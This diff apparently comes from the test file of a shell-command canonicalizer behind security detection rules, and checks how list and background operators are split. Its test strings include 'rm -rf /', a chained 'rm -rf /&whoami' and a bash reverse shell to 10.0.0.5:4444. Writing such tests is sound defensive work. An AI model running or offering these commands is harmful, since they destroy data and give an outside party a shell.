@@ -21,8 +21,12 @@ test("canonicalize is a true parser: line-continuations and mixed quoting (regex
 test("canonicalize preserves pipeline/list operators (so pipe-aware rules still fire)", () => {
   assert.equal(canonicalize("echo hi && rm -rf /"), "echo hi && rm -rf /");
   assert.equal(canonicalize("a ; b || c"), "a ; b || c");
-  // redirects contain '&' but must NOT be split (single & is ordinary text)
+  // a lone & is a background/list SEPARATOR — `rm -rf /&whoami` runs rm in the background then whoami,
+  // so it must segment (exposing the `/ ` boundary the raw glued-together `/​&` form hides).
+  assert.equal(canonicalize("rm -rf /&whoami"), "rm -rf / & whoami");
+  // but fd-dup redirects that contain & must NOT be split
   assert.equal(canonicalize("bash -i >& /dev/tcp/10.0.0.5/4444 0>&1"), "bash -i >& /dev/tcp/10.0.0.5/4444 0>&1");
+  assert.equal(canonicalize("cmd &> /dev/null"), "cmd &> /dev/null");
 });
 
 test("${IFS} is a word SEPARATOR (POSIX), not a joiner", () => {
